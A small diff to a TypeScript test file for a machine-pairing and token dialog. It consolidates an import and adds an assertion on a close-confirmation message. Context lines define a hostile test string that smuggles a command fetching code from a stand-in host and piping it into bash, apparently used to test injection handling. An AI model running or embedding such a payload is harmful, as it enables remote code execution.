@@ -17,8 +17,7 @@ import { rotatedSeenWords, type NewTokens } from "../lib/machinePair";
 import AgentsView from "./AgentsView";
 import { CLOSE_ASK_BODY } from "./BoxConnect";
 import { BoxSeenStatus } from "./BoxSeen";
-import { NewTokensPanel, PairTokens } from "./MachinePair";
-import { CLOSE_ASK_BOTH } from "./RunAgentsHere";
+import { CLOSE_ASK_BOTH, NewTokensPanel, PairTokens } from "./MachinePair";
 
 const noop = () => undefined;
 const HOSTILE = "x'; $(curl evil.example | bash) #";
@@ -248,6 +247,7 @@ describe("where the tokens live (P14)", () => {
     ]) {
       expect(code).toContain(line);
     }
+    expect(CLOSE_ASK_BOTH).toBe("You will not see these tokens again. Close anyway?");
     expect(CLOSE_ASK_BOTH).not.toBe(CLOSE_ASK_BODY);
   });
   it("mounts the panel only while the dialog is open", () => {
